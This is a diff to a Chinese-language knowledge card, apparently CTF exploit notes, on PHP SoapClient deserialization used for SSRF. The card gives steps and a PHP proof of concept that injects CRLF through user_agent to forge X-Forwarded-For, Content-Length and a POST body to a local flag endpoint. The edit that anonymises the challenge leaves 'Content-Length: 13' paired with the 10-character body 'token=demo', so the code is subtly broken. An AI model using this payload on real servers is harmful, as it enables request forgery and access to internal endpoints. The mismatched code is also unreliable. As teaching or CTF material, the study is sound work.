@@ -10,7 +10,6 @@ aliases:
 - SoapClient __call
 - user_agent CRLF 注入
 - SoapClient 伪造 X-Forwarded-For
-- ctfshow web259
 - PHP 原生类 SSRF
 tags:
 - php
@@ -29,7 +28,7 @@ updated: '2026-11-11'
 verification:
   verified_by: verifier-V534
   verified_at: '2026-11-11T17:21:26+08:00'
-  notes: 已对照原文全文与16张截图逐张核对：原文 SoapClient 章节给出 __call 触发方式（访问不存在方法）、构造函数 location/uri/user_agent 三参数、CRLF 注入与 ctfshow web259 的 XFF 两次 array_pop 逻辑，卡片原理/PoC/步骤与之一致。affected_versions：原文未写受影响 PHP 版本，保持为空。dedup_review 核对成立：现有 web-php-deserialization-session-soapclient-crlf-ssrf 的入口是 session.serialize_handler 不一致注入，目标是往攻击者 session 写 flag；本卡入口是直接 unserialize 用户参数后调用不存在方法，目标是 ctfshow web259 的 XFF 校验加 token 写 flag.txt，触发条件/PoC/环境不同，保留为并列场景不删除。
+  notes: 已对照原文全文与16张截图逐张核对：原文 SoapClient 章节给出 __call 触发方式（访问不存在方法）、构造函数 location/uri/user_agent 三参数、CRLF 注入与 某题 的 XFF 两次 array_pop 逻辑，卡片原理/PoC/步骤与之一致。affected_versions：原文未写受影响 PHP 版本，保持为空。dedup_review 核对成立：现有 web-php-deserialization-session-soapclient-crlf-ssrf 的入口是 session.serialize_handler 不一致注入，目标是往攻击者 session 写 flag；本卡入口是直接 unserialize 用户参数后调用不存在方法，目标是 某题 的 XFF 校验加 token 写 flag.txt，触发条件/PoC/环境不同，保留为并列场景不删除。
 ---
 
 ## 一句话结论
@@ -56,7 +55,7 @@ PHP 的 `SoapClient` 在非 WSDL 模式下只要设置 `location` 与 `uri`，�
 
 1. 确认入口：`unserialize($_GET['vip'])` 后存在 `$vip->某不存在方法()` 之类的调用。
 2. 构造 SoapClient：`new SoapClient(null, ['location'=>'http://127.0.0.1/flag.php','uri'=>'http://127.0.0.1/','user_agent'=>...])`。
-3. 在 `user_agent` 中写入 `\r\n` 注入 `X-Forwarded-For: 127.0.0.1`、`Content-Type: application/x-www-form-urlencoded`、正确的 `Content-Length`，再接两个换行和伪造的 POST body（如 `token=ctfshow`）。
+3. 在 `user_agent` 中写入 `\r\n` 注入 `X-Forwarded-For: 127.0.0.1`、`Content-Type: application/x-www-form-urlencoded`、正确的 `Content-Length`，再接两个换行和伪造的 POST body（如 `token=demo`）。
 4. `serialize()` 后 URL 编码，作为入口参数提交；应用调用不存在方法触发 `__call`，服务端向 `location` 发起伪造请求。
 5. 检查目标接口的副作用（写文件、写 session、改配置）；若接口需要多次 array_pop 取 XFF，按后端逻辑调整 XFF 值的个数（如 `x,y,z` 两次 array_pop 后取 `y`）。
 6. 若 `location` 为外部地址，可直接观察攻击者服务器收到的请求，确认 SSRF。
@@ -66,12 +65,12 @@ PHP 的 `SoapClient` 在非 WSDL 模式下只要设置 `location` 与 `uri`，�
 ```php
 <?php
 $target = 'http://127.0.0.1/flag.php';
-$post_string = 'token=ctfshow';
+$post_string = 'token=demo';
 $ua = "test\r\n" .
       "X-Forwarded-For: 127.0.0.1,127.0.0.1\r\n" .
       "Content-Type: application/x-www-form-urlencoded\r\n" .
       "Content-Length: 13\r\n\r\n" .
-      "token=ctfshow";
+      "token=demo";
 $b = new SoapClient(null, array(
     'location' => $target,
     'user_agent' => $ua,
